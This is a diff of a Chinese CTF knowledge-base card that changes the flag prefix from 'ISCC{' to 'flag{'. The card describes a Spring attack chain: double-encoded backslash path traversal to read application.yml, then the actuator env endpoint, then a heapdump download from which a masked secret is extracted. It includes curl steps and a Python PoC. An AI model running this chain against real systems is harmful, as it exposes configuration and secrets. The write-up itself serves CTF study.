@@ -23,7 +23,7 @@ updated: '2026-11-06'
 verification:
   verified_by: verifier-V127
   verified_at: '2026-11-06T04:22:41+08:00'
-  notes: 已对照原文核对：/config/app/..%255c..%255c..%255c/application.yml 双重解码+反斜杠归一化读 /app/application.yml、base-path /internal-monitor-xyz123、env 暴露 SYSTEM_DIAGNOSTIC_BACKUP_DOWNLOAD_PATH、FLAG 被 ****** 掩码、下载 HPROF 快照 strings 得 ISCC{Double_Decode_Spring_Bingo_2026}，均与卡片一致。未验证点：PoC 未本机复跑；原文无组件受影响版本；frontmatter 无 sources/source_url。
+  notes: 已对照原文核对：/config/app/..%255c..%255c..%255c/application.yml 双重解码+反斜杠归一化读 /app/application.yml、base-path /internal-monitor-xyz123、env 暴露 SYSTEM_DIAGNOSTIC_BACKUP_DOWNLOAD_PATH、FLAG 被 ****** 掩码、下载 HPROF 快照 strings 得 flag{Double_Decode_Spring_Bingo_2026}，均与卡片一致。未验证点：PoC 未本机复跑；原文无组件受影响版本；frontmatter 无 sources/source_url。
 url: /docs/web/java/framework/spring/web-java-framework-spring-config-double-decode-backslash-traversal-heapdump/
 draft: false
 kb_aliases:
@@ -45,7 +45,7 @@ kb_aliases:
 - **双重解码**：Servlet 容器/路由层先对 URL 解码一次，`%25` 变成 `%`，因此 `%255c` 变成 `%5c`；控制器再调用 `URLDecoder.decode(profile)`，`%5c` 才变成反斜杠 `\`。过滤器只在第一层看到 `%255c`，匹配不到 `../`。
 - **反斜杠归一化**：控制器随后 `profile.replace("\\", "/")`，把 `..\..\..\` 变成 `../../..`；`Path.normalize()` 消掉 `..`，从 `root/app/resources/config/app` 回退到 `root/app`。
 - **配置读取**：`/app/application.yml` 暴露 actuator 的 `management.endpoints.web.base-path`（如 `/internal-monitor-xyz123`）与 `exposure.include: env`。
-- **actuator env → heapdump**：`env` 端点返回 `SYSTEM_DIAGNOSTIC_BACKUP_DOWNLOAD_PATH`，指向 HPROF 快照；`FLAG` 环境变量在 env 中被掩码为 `******`，但堆中仍保留明文 `String`，`strings | grep ISCC{` 即可。
+- **actuator env → heapdump**：`env` 端点返回 `SYSTEM_DIAGNOSTIC_BACKUP_DOWNLOAD_PATH`，指向 HPROF 快照；`FLAG` 环境变量在 env 中被掩码为 `******`，但堆中仍保留明文 `String`，`strings | grep flag{` 即可。
 - **为什么不是普通穿越**：只对 `profile` 做二次解码，`app`/`filename` 里的 `..` 仍会被过滤；必须把穿越段放在 `profile` 参数中。
 
 ## 触发条件
@@ -61,7 +61,7 @@ kb_aliases:
 2. 用 `curl --path-as-is` 发送 `/config/app/..%255c..%255c..%255c/application.yml?resolvePlaceholders=false`，读取主配置。
 3. 从主配置提取 `management.endpoints.web.base-path` 与暴露的端点。
 4. `GET <base-path>/env`，搜索 `SYSTEM_DIAGNOSTIC_BACKUP_DOWNLOAD_PATH`（或同类快照路径），注意 `FLAG` 可能已被掩码。
-5. 下载快照（HPROF heapdump），`strings -n 4 snapshot.dat | grep 'ISCC{'` 或 `grep -a` 提取 flag。
+5. 下载快照（HPROF heapdump），`strings -n 4 snapshot.dat | grep 'flag{'` 或 `grep -a` 提取 flag。
 6. 若 heapdump 很大，用 `strings` 流式处理，避免整文件载入内存。
 
 ## PoC
@@ -78,7 +78,7 @@ env = urllib.request.urlopen(base + actuator + "/env").read().decode("utf-8", "r
 snapshot = re.search(r'"SYSTEM_DIAGNOSTIC_BACKUP_DOWNLOAD_PATH"\s*:\s*"([^"]+)"', env).group(1)
 
 blob = urllib.request.urlopen(base + snapshot).read()
-print(re.search(rb"ISCC\{[^}\r\n\x00]{1,120}\}", blob).group(0).decode())
+print(re.search(rb"flag\{[^}\r\n\x00]{1,120}\}", blob).group(0).decode())
 ```
 
 ## 变体与关联
